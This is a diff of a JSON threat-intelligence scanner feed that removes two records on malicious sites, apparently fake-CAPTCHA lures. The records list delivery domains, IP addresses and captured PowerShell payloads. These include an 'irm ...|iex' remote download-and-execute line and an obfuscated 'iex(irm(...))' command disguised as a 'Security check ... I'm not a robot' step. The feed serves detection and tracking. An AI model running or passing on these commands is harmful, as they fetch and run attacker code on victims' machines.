@@ -737,42 +737,5 @@
     ],
     "ReportId": "cmxinq7pl05dc0omlolk72pqz",
     "ScannedAt": "2026-12-11T07:21:12.392000+00:00"
-  },
-  {
-    "UrlDomain": "m.savoybetting750.com",
-    "DeliveryUrl": [
-      "reptllsch01.cc"
-    ],
-    "PayloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=d121"
-    ],
-    "IP": [
-      "116.118.0.216"
-    ],
-    "Related": [
-      {
-        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=d121|iex",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=d121|iex",
-    "ResolvedDownloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=d121|iex"
-    ],
-    "ReportId": "cmxinnika05cs0omlit482glc",
-    "ScannedAt": "2026-12-11T07:19:06.455000+00:00"
-  },
-  {
-    "UrlDomain": "vesidearslanacente.com.tr",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "51.68.186.200"
-    ],
-    "Related": [],
-    "Payload": "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxinn7ht05bx0oml7ovo5ddh",
-    "ScannedAt": "2026-12-11T07:18:52.165000+00:00"
   }
 ]
